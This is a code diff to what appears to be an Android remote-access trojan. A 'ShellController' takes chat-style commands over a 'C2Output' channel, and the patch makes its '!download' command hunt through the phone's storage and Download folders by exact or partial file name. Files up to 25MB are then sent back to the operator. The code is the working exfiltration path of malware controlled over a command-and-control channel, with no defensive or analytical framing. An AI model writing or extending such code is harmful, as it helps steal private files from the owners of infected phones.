@@ -435,13 +435,42 @@ class ShellController(private val ctx: Context) {
     }
 
     private fun resolveFilePath(path: String): File {
-        val f = File(path)
-        if (f.exists()) return f
-        val rel = File(shellWorkingDir, path)
-        if (rel.exists()) return rel
-        val sdcard = File("/sdcard", path.trimStart('/'))
-        if (sdcard.exists()) return sdcard
+        val trimmed = path.trim()
+        val f = File(trimmed)
+        if (f.exists() && f.isFile) return f
+        val rel = File(shellWorkingDir, trimmed)
+        if (rel.exists() && rel.isFile) return rel
+        val sdcard = File("/sdcard", trimmed.trimStart('/'))
+        if (sdcard.exists() && sdcard.isFile) return sdcard
+        val sdcardDownload = File("/sdcard/Download", trimmed.trimStart('/'))
+        if (sdcardDownload.exists() && sdcardDownload.isFile) return sdcardDownload
+        val sdcardLower = File("/sdcard/download", trimmed.trimStart('/'))
+        if (sdcardLower.exists() && sdcardLower.isFile) return sdcardLower
+        val emulated = File("/storage/emulated/0", trimmed.trimStart('/'))
+        if (emulated.exists() && emulated.isFile) return emulated
         return f
+    }
+
+    private fun findFileByName(name: String): File? {
+        val dirs = listOf(
+            File(shellWorkingDir),
+            File("/sdcard"),
+            File("/sdcard/Download"),
+            File("/sdcard/download"),
+            File("/storage/emulated/0"),
+            File("/storage/emulated/0/Download"),
+        )
+        for (dir in dirs) {
+            if (!dir.exists() || !dir.isDirectory) continue
+            val match = dir.listFiles()?.firstOrNull { it.name.equals(name, ignoreCase = true) }
+            if (match != null) return match
+        }
+        for (dir in dirs) {
+            if (!dir.exists() || !dir.isDirectory) continue
+            val match = dir.listFiles()?.firstOrNull { it.name.contains(name, ignoreCase = true) }
+            if (match != null) return match
+        }
+        return null
     }
 
     private suspend fun handleDownload(payload: String?, d: C2Output): String? {
@@ -450,9 +479,12 @@ class ShellController(private val ctx: Context) {
             d.sendMsg(":arrow_down: **!download**\nDownload a file from the device.\nUsage: `!download <file_path>`\nMax 25MB.")
             return null
         }
-        val file = resolveFilePath(filePath)
+        var file = resolveFilePath(filePath)
+        if (!file.exists() || !file.isFile) {
+            file = findFileByName(filePath) ?: file
+        }
         var bytes: ByteArray? = null
-        if (file.exists() && file.canRead()) {
+        if (file.exists() && file.canRead() && file.isFile) {
             if (file.length() > 25 * 1024 * 1024) {
                 d.sendMsg(":x: **File too large** (${file.length() / 1024 / 1024}MB). Max 25MB.")
                 return null
@@ -468,7 +500,7 @@ class ShellController(private val ctx: Context) {
                 d.sendFile(":inbox_tray: **${file.name}** (${b.size / 1024}KB)", file.name, b)
             } else {
                 tmp.delete()
-                d.sendMsg(":x: **Cannot read file**: `$filePath`")
+                d.sendMsg(":x: **Cannot read file**: `$filePath`\nTry: `!find ${file.name}` or `!ls`")
             }
             return null
         }
